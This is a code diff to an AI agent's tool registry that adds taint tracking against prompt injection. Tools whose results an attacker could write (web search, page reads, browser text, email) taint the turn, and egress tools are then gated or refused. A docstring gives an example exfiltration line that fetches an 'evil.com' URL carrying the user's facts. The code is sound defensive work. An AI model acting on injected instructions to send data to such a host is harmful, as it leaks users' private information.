@@ -37,6 +37,14 @@ class ToolDef:
       the tool-call args. Describers must redact sensitive values (e.g.
       browser_fill shows the selector, never the value; send_email shows
       recipient and subject, never the body).
+    - untrusted_source: the tool's RESULT is text an attacker could have
+      authored (web pages, search snippets, email bodies) — running it
+      taints the rest of the turn (Milestone AI).
+    - taint_gated: an egress channel for the prompt-injection exfiltration
+      class ("fetch https://evil.com/?d=<facts>") — once the turn is
+      tainted, this tool pauses for approval (interactive) or is refused
+      (autonomous tasks). The FIRST fetch in a clean turn stays ungated by
+      design: nothing untrusted has entered yet.
     """
 
     schema: dict
@@ -45,9 +53,19 @@ class ToolDef:
     requires_approval: bool = False
     remote_blocked: bool = False
     describe: Callable[[dict], str] | None = None
+    untrusted_source: bool = False
+    taint_gated: bool = False
 
 
 # --- Approval/audit describers -------------------------------------------------
+
+
+def _desc_web_search(args: dict) -> str:
+    return f"Search the web for: {args.get('query')}"
+
+
+def _desc_read_page(args: dict) -> str:
+    return f"Fetch the page at: {args.get('url')}"
 
 
 def _desc_run_shell(args: dict) -> str:
@@ -144,6 +162,9 @@ INSTRUCTIONS_PREAMBLE = (
 TOOL_DEFS: dict[str, ToolDef] = {
     "web_search": ToolDef(
         group="core",
+        untrusted_source=True,
+        taint_gated=True,
+        describe=_desc_web_search,
         usage=(
             "Call web_search when you need current information or the user asks you to look "
             "something up."
@@ -170,6 +191,9 @@ TOOL_DEFS: dict[str, ToolDef] = {
     ),
     "read_page": ToolDef(
         group="core",
+        untrusted_source=True,
+        taint_gated=True,
+        describe=_desc_read_page,
         usage=(
             "Call read_page when the user gives you a specific URL or asks you to read a "
             "specific page — web_search only returns short snippets, not full page content."
@@ -362,6 +386,7 @@ TOOL_DEFS: dict[str, ToolDef] = {
     "browser_get_text": ToolDef(
         group="browser",
         requires_approval=True,
+        untrusted_source=True,
         describe=_desc_browser_get_text,
         schema={
             "type": "function",
@@ -447,6 +472,7 @@ TOOL_DEFS: dict[str, ToolDef] = {
     ),
     "read_email": ToolDef(
         group="email",
+        untrusted_source=True,
         schema={
             "type": "function",
             "function": {
